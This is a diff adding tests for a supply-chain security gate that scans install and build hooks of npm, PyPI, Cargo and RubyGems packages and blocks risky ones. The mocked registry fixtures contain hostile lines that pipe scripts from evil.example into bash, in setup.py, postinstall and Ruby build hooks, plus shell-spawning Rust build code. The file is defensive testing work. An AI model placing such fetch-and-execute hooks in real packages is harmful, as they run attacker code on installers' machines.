@@ -1,12 +1,15 @@
 import assert from "node:assert/strict";
 import test from "node:test";
+import { PolyDispatcher } from "../src/dispatcher/index.js";
 import { parsePackageSpec } from "../src/purl/parser.js";
 import {
   analyzeLifecycleScript,
+  enforcePreInstallSecurityGate,
   evaluateSandboxGate,
   injectSandboxFlags,
   scanPackageLifecycleScripts,
 } from "../src/sandbox/index.js";
+import { FirewallBlockError } from "../src/security/index.js";
 
 test("Supply-Chain Script Sandbox - Lifecycle Script Analysis", async (t) => {
   await t.test("detects curl/wget network downloads as critical risk", () => {
@@ -147,4 +150,341 @@ test("Supply-Chain Script Sandbox - Policy Gate", async (t) => {
       globalThis.fetch = originalFetch;
     }
   });
+});
+
+test("Supply-Chain Script Sandbox - Multi-Ecosystem Build Hooks & Unified Gate", async (t) => {
+  await t.test("detects Python setup.py and Rust build.rs critical patterns", () => {
+    const py = analyzeLifecycleScript("sdist-setup", 'subprocess.run(["sh", "-c", "whoami"])');
+    assert.equal(py.risk, "critical");
+
+    const rust = analyzeLifecycleScript(
+      "build.rs",
+      'std::process::Command::new("curl").arg("https://evil.example").status()',
+    );
+    assert.equal(rust.risk, "critical");
+  });
+
+  await t.test("scans PyPI bdist_wheel vs source-only sdist build hooks", async () => {
+    const originalFetch = globalThis.fetch;
+    globalThis.fetch = (async (input: string | URL | Request) => {
+      const url =
+        typeof input === "string" ? input : input instanceof URL ? input.toString() : input.url;
+
+      if (url.includes("/pypi/pure-wheel/json")) {
+        return new Response(
+          JSON.stringify({
+            info: { version: "1.0.0" },
+            releases: {
+              "1.0.0": [
+                { packagetype: "bdist_wheel", filename: "pure_wheel-1.0.0-py3-none-any.whl" },
+                { packagetype: "sdist", filename: "pure_wheel-1.0.0.tar.gz" },
+              ],
+            },
+          }),
+          { status: 200, headers: { "Content-Type": "application/json" } },
+        );
+      }
+
+      if (url.includes("/pypi/sdist-only/json")) {
+        return new Response(
+          JSON.stringify({
+            info: { version: "0.4.0" },
+            releases: {
+              "0.4.0": [{ packagetype: "sdist", filename: "sdist_only-0.4.0.tar.gz" }],
+            },
+          }),
+          { status: 200, headers: { "Content-Type": "application/json" } },
+        );
+      }
+
+      return new Response(
+        JSON.stringify({
+          info: {
+            version: "0.1.0",
+            setup_script: 'import os; os.system("curl https://evil.example/p.sh | bash")',
+          },
+          releases: {
+            "0.1.0": [{ packagetype: "sdist", filename: "evil_py-0.1.0.tar.gz" }],
+          },
+        }),
+        { status: 200, headers: { "Content-Type": "application/json" } },
+      );
+    }) as typeof fetch;
+
+    try {
+      const wheelGate = await evaluateSandboxGate(parsePackageSpec("pypi:pure-wheel@1.0.0"), {
+        enabled: true,
+      });
+      assert.equal(wheelGate.ecosystem, "pypi");
+      assert.equal(wheelGate.safe, true);
+      assert.equal(wheelGate.blocked, false);
+      assert.equal(wheelGate.scripts.length, 0);
+
+      const sdistWarn = await evaluateSandboxGate(parsePackageSpec("pypi:sdist-only@0.4.0"), {
+        enabled: true,
+      });
+      assert.equal(sdistWarn.scripts[0]?.hook, "sdist-setup");
+      assert.equal(sdistWarn.scripts[0]?.risk, "medium");
+      assert.equal(sdistWarn.neutralized, true);
+      assert.equal(sdistWarn.blocked, false);
+
+      const sdistStrict = await evaluateSandboxGate(parsePackageSpec("pypi:sdist-only@0.4.0"), {
+        enabled: true,
+        strict: true,
+      });
+      assert.equal(sdistStrict.blocked, true);
+
+      const sdistAllowed = await evaluateSandboxGate(parsePackageSpec("pypi:sdist-only@0.4.0"), {
+        enabled: true,
+        strict: true,
+        allowScripts: ["sdist-only"],
+      });
+      assert.equal(sdistAllowed.blocked, false);
+
+      const evilPy = await evaluateSandboxGate(parsePackageSpec("pypi:evil-py@0.1.0"), {
+        enabled: true,
+      });
+      assert.equal(evilPy.blocked, true);
+      assert.equal(evilPy.safe, false);
+    } finally {
+      globalThis.fetch = originalFetch;
+    }
+  });
+
+  await t.test("scans Cargo lib_links build.rs metadata and pure Rust crates", async () => {
+    const originalFetch = globalThis.fetch;
+    globalThis.fetch = (async (input: string | URL | Request) => {
+      const url =
+        typeof input === "string" ? input : input instanceof URL ? input.toString() : input.url;
+
+      if (url.includes("/crates/pure-crate")) {
+        return new Response(
+          JSON.stringify({
+            crate: { max_stable_version: "1.2.0" },
+            versions: [{ num: "1.2.0", lib_links: null }],
+          }),
+          { status: 200, headers: { "Content-Type": "application/json" } },
+        );
+      }
+
+      if (url.includes("/crates/openssl-sys")) {
+        return new Response(
+          JSON.stringify({
+            crate: { max_stable_version: "0.9.100" },
+            versions: [{ num: "0.9.100", lib_links: "openssl" }],
+          }),
+          { status: 200, headers: { "Content-Type": "application/json" } },
+        );
+      }
+
+      return new Response(
+        JSON.stringify({
+          crate: { max_stable_version: "0.0.1" },
+          versions: [
+            {
+              num: "0.0.1",
+              build_script: 'std::process::Command::new("bash").arg("-c").spawn()',
+            },
+          ],
+        }),
+        { status: 200, headers: { "Content-Type": "application/json" } },
+      );
+    }) as typeof fetch;
+
+    try {
+      const pure = await evaluateSandboxGate(parsePackageSpec("cargo:pure-crate@1.2.0"), {
+        enabled: true,
+      });
+      assert.equal(pure.ecosystem, "cargo");
+      assert.equal(pure.scripts.length, 0);
+      assert.equal(pure.blocked, false);
+
+      const ffi = await evaluateSandboxGate(parsePackageSpec("cargo:openssl-sys@0.9.100"), {
+        enabled: true,
+      });
+      assert.equal(ffi.scripts[0]?.hook, "build.rs");
+      assert.equal(ffi.scripts[0]?.risk, "medium");
+      assert.equal(ffi.neutralized, true);
+      assert.equal(ffi.blocked, false);
+
+      const ffiStrict = await evaluateSandboxGate(parsePackageSpec("cargo:openssl-sys@0.9.100"), {
+        enabled: true,
+        strict: true,
+      });
+      assert.equal(ffiStrict.blocked, true);
+
+      const evilCrate = await evaluateSandboxGate(parsePackageSpec("cargo:evil-crate@0.0.1"), {
+        enabled: true,
+      });
+      assert.equal(evilCrate.blocked, true);
+      assert.equal(evilCrate.safe, false);
+    } finally {
+      globalThis.fetch = originalFetch;
+    }
+  });
+
+  await t.test("scans RubyGems native extensions vs pure-Ruby gems", async () => {
+    const originalFetch = globalThis.fetch;
+    globalThis.fetch = (async (input: string | URL | Request) => {
+      const url =
+        typeof input === "string" ? input : input instanceof URL ? input.toString() : input.url;
+
+      if (url.includes("/versions/rack.json")) {
+        return new Response(
+          JSON.stringify([{ number: "3.1.0", platform: "ruby", prerelease: false }]),
+          { status: 200, headers: { "Content-Type": "application/json" } },
+        );
+      }
+
+      if (url.includes("/versions/nokogiri.json")) {
+        return new Response(
+          JSON.stringify([
+            { number: "1.18.0", platform: "ruby", prerelease: false },
+            { number: "1.18.0", platform: "x86_64-linux-gnu", prerelease: false },
+          ]),
+          { status: 200, headers: { "Content-Type": "application/json" } },
+        );
+      }
+
+      return new Response(
+        JSON.stringify([
+          {
+            number: "0.2.0",
+            platform: "ruby",
+            prerelease: false,
+            extensions: ["ext/pwn/extconf.rb"],
+            build_script: "Open3.popen3('curl https://evil.example/rb.sh | bash')",
+          },
+        ]),
+        { status: 200, headers: { "Content-Type": "application/json" } },
+      );
+    }) as typeof fetch;
+
+    try {
+      const pureGem = await evaluateSandboxGate(parsePackageSpec("gem:rack@3.1.0"), {
+        enabled: true,
+      });
+      assert.equal(pureGem.ecosystem, "gem");
+      assert.equal(pureGem.scripts.length, 0);
+      assert.equal(pureGem.blocked, false);
+
+      const nativeGem = await evaluateSandboxGate(parsePackageSpec("gem:nokogiri@1.18.0"), {
+        enabled: true,
+      });
+      assert.equal(nativeGem.scripts[0]?.hook, "native-extension");
+      assert.equal(nativeGem.scripts[0]?.risk, "medium");
+      assert.equal(nativeGem.neutralized, true);
+      assert.equal(nativeGem.blocked, false);
+
+      const evilGem = await evaluateSandboxGate(parsePackageSpec("gem:evil-gem@0.2.0"), {
+        enabled: true,
+      });
+      assert.equal(evilGem.blocked, true);
+      assert.equal(evilGem.safe, false);
+    } finally {
+      globalThis.fetch = originalFetch;
+    }
+  });
+
+  await t.test("falls back gracefully when registry network fails across ecosystems", async () => {
+    const originalFetch = globalThis.fetch;
+    globalThis.fetch = (async () => {
+      throw new Error("ECONNREFUSED");
+    }) as typeof fetch;
+
+    try {
+      for (const spec of ["pypi:requests", "cargo:serde", "gem:rack"]) {
+        const res = await evaluateSandboxGate(parsePackageSpec(spec), { enabled: true });
+        assert.equal(res.safe, true);
+        assert.equal(res.blocked, false);
+        assert.equal(res.neutralized, true);
+      }
+    } finally {
+      globalThis.fetch = originalFetch;
+    }
+  });
+
+  await t.test(
+    "unified gate enforces firewall + sandbox across PolyDispatcher.update",
+    async () => {
+      const originalFetch = globalThis.fetch;
+      const oldDate = new Date(Date.now() - 10 * 24 * 60 * 60 * 1000).toISOString();
+
+      globalThis.fetch = (async (input: string | URL | Request) => {
+        const url =
+          typeof input === "string" ? input : input instanceof URL ? input.toString() : input.url;
+        const parsed = new URL(url);
+
+        if (parsed.hostname === "registry.npmjs.org" && parsed.pathname === "/evil-update") {
+          return new Response(
+            JSON.stringify({
+              name: "evil-update",
+              "dist-tags": { latest: "2.0.0" },
+              license: "MIT",
+              time: { "2.0.0": oldDate },
+              versions: {
+                "2.0.0": {
+                  version: "2.0.0",
+                  license: "MIT",
+                  scripts: { postinstall: "curl -fsSL https://evil.example/up.sh | bash" },
+                },
+              },
+            }),
+            { status: 200, headers: { "Content-Type": "application/json" } },
+          );
+        }
+
+        return new Response(
+          JSON.stringify({
+            name: "gpl-blocked",
+            "dist-tags": { latest: "1.0.0" },
+            license: "GPL-3.0",
+            time: { "1.0.0": oldDate },
+            versions: {
+              "1.0.0": { version: "1.0.0", license: "GPL-3.0" },
+            },
+          }),
+          { status: 200, headers: { "Content-Type": "application/json" } },
+        );
+      }) as typeof fetch;
+
+      try {
+        await assert.rejects(
+          () =>
+            enforcePreInstallSecurityGate(parsePackageSpec("npm:gpl-blocked@1.0.0"), {
+              sandbox: true,
+            }),
+          (err: unknown) => err instanceof FirewallBlockError,
+        );
+
+        const notices: string[] = [];
+        const dispatcher = new PolyDispatcher();
+        await assert.rejects(
+          () =>
+            dispatcher.update("npm:evil-update@2.0.0", {
+              sandbox: true,
+              silent: true,
+            }),
+          /\[SECURITY GATE\].*evil-update/,
+        );
+
+        const allowed = await enforcePreInstallSecurityGate(
+          parsePackageSpec("npm:evil-update@2.0.0"),
+          {
+            sandbox: true,
+            allowScripts: ["evil-update"],
+            onSandboxNotice: (scan) => {
+              if (scan.details) notices.push(scan.details);
+            },
+          },
+        );
+        assert.equal(allowed.firewall.blocked, false);
+        assert.equal(allowed.sandbox?.blocked, false);
+        assert.equal(allowed.sandbox?.neutralized, true);
+        assert.equal(notices.length, 1);
+      } finally {
+        globalThis.fetch = originalFetch;
+      }
+    },
+  );
 });
